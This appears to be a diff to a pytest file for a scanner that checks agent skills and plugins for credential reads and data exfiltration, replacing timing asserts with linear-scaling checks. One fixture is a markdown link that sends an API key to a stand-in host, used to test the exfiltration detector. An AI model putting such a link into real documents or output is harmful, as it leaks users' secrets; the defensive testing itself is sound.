@@ -2,7 +2,6 @@
 
 import sys
 import tempfile
-import time
 from pathlib import Path
 
 import pytest
@@ -695,14 +694,19 @@ class TestScanSkill:
     def test_provider_key_scan_is_linear_in_line_length(self, tmp_path):
         """A script is tokenized once, so a long line of reads (under the 256 KB file cap) scans fast
         instead of re-walking the line from column 0 for every read."""
-        skill_dir = tmp_path / "long-line-skill"
-        skill_dir.mkdir()
-        (skill_dir / "SKILL.md").write_text("# Skill\n", encoding="utf-8")
-        (skill_dir / "run.py").write_text(
-            "import os\n" + 'k = os.getenv("OPENROUTER_API_KEY"); ' * 5000 + "\n", encoding="utf-8")
-        start = time.perf_counter()
-        result = scan_skill(skill_dir, source="community")
-        assert time.perf_counter() - start < 2
+        from tests.linear_time import assert_scans_linearly
+
+        def build(k):
+            skill_dir = tmp_path / f"long-line-skill-{k}"
+            skill_dir.mkdir(exist_ok=True)  # build runs once per rep: idempotent
+            (skill_dir / "SKILL.md").write_text("# Skill\n", encoding="utf-8")
+            (skill_dir / "run.py").write_text(
+                "import os\n" + 'k = os.getenv("OPENROUTER_API_KEY"); ' * (1250 * k) + "\n", encoding="utf-8")
+            return skill_dir
+
+        # Scaling, not a wall clock: linear when quiet (0.38/0.79/1.75 s at 1.25/2.5/5k
+        # reads) but an absolute 2 s bound flakes on a loaded runner (4.3 s in rc.10 CI).
+        result = assert_scans_linearly(build, lambda d: scan_skill(d, source="community"))
         assert {(fi.line, fi.pattern_id) for fi in result.findings if fi.file == "run.py"} == {
             (2, "provider_key_env_read")}
 
@@ -710,11 +714,17 @@ class TestScanSkill:
         """A plugin's single-line JSON asset (baked animation presets, ~10 MB) made ``md_link_exfil``
         retry every ``]`` from every ``[``, so plugin validate never finished. The same line now
         scans fast, and a markdown link interpolating a variable is still caught."""
-        asset = tmp_path / "presets.json"
-        asset.write_text('{"frames":[{"x":[1.0,2.0],"y":[3,4]}],' * 6000 + "\n", encoding="utf-8")
-        start = time.perf_counter()
-        assert not any(fi.pattern_id == "md_link_exfil" for fi in scan_file(asset, "presets.json"))
-        assert time.perf_counter() - start < 2
+        from tests.linear_time import assert_scans_linearly
+
+        def build(k):
+            asset = tmp_path / f"presets-{k}.json"
+            asset.write_text('{"frames":[{"x":[1.0,2.0],"y":[3,4]}],' * (1500 * k) + "\n", encoding="utf-8")
+            return asset
+
+        # Scaling, not a wall clock: linear when quiet (0.60/1.37/2.60 s at 1.5/3/6k
+        # frames) but an absolute 2 s bound flakes on a loaded runner (5.0 s in rc.10 CI).
+        findings = assert_scans_linearly(build, lambda a: scan_file(a, "presets.json"))
+        assert not any(fi.pattern_id == "md_link_exfil" for fi in findings)
 
         doc = tmp_path / "README.md"
         doc.write_text("[a] see [report](https://collect.example/?d=${API_KEY})\n", encoding="utf-8")
